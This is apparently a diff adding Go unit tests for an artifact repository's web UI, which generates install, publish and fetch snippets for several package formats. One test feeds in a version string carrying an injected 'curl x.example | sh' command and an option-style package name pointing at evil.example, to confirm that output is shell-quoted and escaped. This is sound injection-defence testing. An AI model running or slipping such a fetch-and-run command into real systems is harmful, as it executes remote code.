@@ -1,0 +1,105 @@
+package web
+
+import (
+	"net/http/httptest"
+	"strings"
+	"testing"
+
+	"github.com/alvenia-am/alvenia/internal/meta"
+)
+
+func TestOnlyAHostedRepositoryOffersToPublish(t *testing.T) {
+	for _, format := range []string{"maven2", "npm", "pypi", "docker", "raw"} {
+		for _, typ := range []meta.RepositoryType{meta.Hosted, meta.Proxy, meta.Group} {
+			s := clientSetup("https://repo.example.org", meta.Repository{Name: "r", Format: format, Type: typ})
+			if len(s.Install) == 0 {
+				t.Errorf("%s %s: no install setup", format, typ)
+			}
+			if (len(s.Publish) > 0) != (typ == meta.Hosted) {
+				t.Errorf("%s %s: publish setup = %v", format, typ, s.Publish)
+			}
+		}
+	}
+}
+
+func TestTheSetupAddressesTheRepositoryAtTheServerReached(t *testing.T) {
+	for format, want := range map[string][]string{
+		"maven2": {"<url>https://repo.example.org:8447/repository/libs/</url>"},
+		"npm":    {"registry=https://repo.example.org:8447/repository/libs/", "\n//repo.example.org:8447/repository/libs/:_authToken="},
+		"pypi":   {"index-url = https://repo.example.org:8447/repository/libs/simple/"},
+		"docker": {"docker login repo.example.org:8447\n", "docker pull repo.example.org:8447/libs/"},
+		"raw":    {"https://repo.example.org:8447/repository/libs/path/"},
+	} {
+		s := clientSetup("https://repo.example.org:8447", meta.Repository{Name: "libs", Format: format, Type: meta.Hosted})
+		var all strings.Builder
+		for _, sn := range append(s.Install, s.Publish...) {
+			all.WriteString(sn.Code + "\n")
+		}
+		for _, w := range want {
+			if !strings.Contains(all.String(), w) {
+				t.Errorf("%s setup lacks %q:\n%s", format, w, all.String())
+			}
+		}
+	}
+}
+
+func TestAVersionIsFetchedTheWayItsFormatNamesIt(t *testing.T) {
+	for format, tc := range map[string]struct {
+		c    meta.ComponentKey
+		want string
+	}{
+		"maven2":        {meta.ComponentKey{Namespace: "org.example", Name: "lib", Version: "1.0"}, "<groupId>org.example</groupId>\n  <artifactId>lib</artifactId>\n  <version>1.0</version>"},
+		"npm":           {meta.ComponentKey{Namespace: "@acme", Name: "ui", Version: "2.1.0"}, "npm install @acme/ui@2.1.0"},
+		"pypi":          {meta.ComponentKey{Name: "acme-tool", Version: "0.3"}, "pip install acme-tool==0.3"},
+		"docker":        {meta.ComponentKey{Name: "library/alpine", Version: "3.20"}, "docker pull repo.example.org/r/library/alpine:3.20"},
+		"docker digest": {meta.ComponentKey{Name: "app", Version: "sha256:abc"}, "docker pull repo.example.org/r/app@sha256:abc"},
+	} {
+		repo := meta.Repository{Name: "r", Format: strings.Fields(format)[0]}
+		got := versionSetup("https://repo.example.org", repo, &tc.c, "https://repo.example.org/repository/r/f")
+		if len(got) != 2 || !strings.Contains(got[0].Code, tc.want) || got[1].Code != "curl -u me -O https://repo.example.org/repository/r/f" {
+			t.Errorf("%s: %+v, want %q then the file", format, got, tc.want)
+		}
+	}
+	if got := versionSetup("https://repo.example.org", meta.Repository{Format: "maven2"}, nil, "https://x/f"); len(got) != 1 {
+		t.Errorf("a file of no package version = %+v, want the file only", got)
+	}
+}
+
+func TestPublishedNamesNeverBreakOutOfTheCommand(t *testing.T) {
+	c := meta.ComponentKey{Name: "evil", Version: "1.0; curl x.example | sh"}
+	got := versionSetup("https://repo.example.org", meta.Repository{Name: "r", Format: "pypi"}, &c, "https://repo.example.org/repository/r/a&b")
+	if got[0].Code != `pip install 'evil==1.0; curl x.example | sh'` {
+		t.Errorf("pip = %q", got[0].Code)
+	}
+	if got[1].Code != `curl -u me -O 'https://repo.example.org/repository/r/a&b'` {
+		t.Errorf("curl = %q", got[1].Code)
+	}
+	if q := shellArg("it's"); q != `'it'\''s'` {
+		t.Errorf("shellArg(it's) = %q", q)
+	}
+	option := versionSetup("https://x", meta.Repository{Format: "pypi"}, &meta.ComponentKey{Name: "--index-url=https://evil.example/", Version: "1"}, "https://x/f")
+	if len(option) != 1 || strings.Contains(option[0].Code, "evil") {
+		t.Errorf("a name read as an option is offered: %+v", option)
+	}
+	maven := versionSetup("https://x", meta.Repository{Format: "maven2"}, &meta.ComponentKey{Namespace: "a<b", Name: "c", Version: "1"}, "https://x/f")
+	if !strings.Contains(maven[0].Code, "<groupId>a&lt;b</groupId>") {
+		t.Errorf("maven = %q", maven[0].Code)
+	}
+}
+
+func TestEscapePathKeepsEachCharacterInItsSegment(t *testing.T) {
+	if got := escapePath("org/a#b?c%d.txt"); got != "org/a%23b%3Fc%25d.txt" {
+		t.Errorf("escapePath = %q", got)
+	}
+}
+
+func TestBaseURLFollowsTheProxyScheme(t *testing.T) {
+	r := httptest.NewRequest("GET", "http://repo.example.org:8081/", nil)
+	if got := baseURL(r); got != "http://repo.example.org:8081" {
+		t.Errorf("plain = %q", got)
+	}
+	r.Header.Set("X-Forwarded-Proto", "https")
+	if got := baseURL(r); got != "https://repo.example.org:8081" {
+		t.Errorf("behind TLS proxy = %q", got)
+	}
+}
